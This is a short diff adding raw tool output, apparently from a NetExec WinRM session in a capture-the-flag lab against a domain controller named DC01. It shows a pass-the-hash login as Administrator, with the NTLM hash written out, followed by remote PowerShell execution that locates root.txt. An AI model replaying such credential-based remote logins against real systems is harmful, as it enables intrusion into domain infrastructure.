@@ -1,0 +1,8 @@
+WINRM                    10.0.21.178     5985   DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) 
+WINRM                    10.0.21.178     5985   DC01             [+] hacksmarter.local\Administrator:4366ec0f86e29be2a4a5e87a1ba922ec (Pwn3d!)
+WINRM                    10.0.21.178     5985   DC01             [+] Executed command (shell type: powershell)
+WINRM                    10.0.21.178     5985   DC01             
+WINRM                    10.0.21.178     5985   DC01             FullName                                Length
+WINRM                    10.0.21.178     5985   DC01             --------                                ------
+WINRM                    10.0.21.178     5985   DC01             C:\Users\Administrator\Desktop\root.txt     32
+WINRM                    10.0.21.178     5985   DC01             
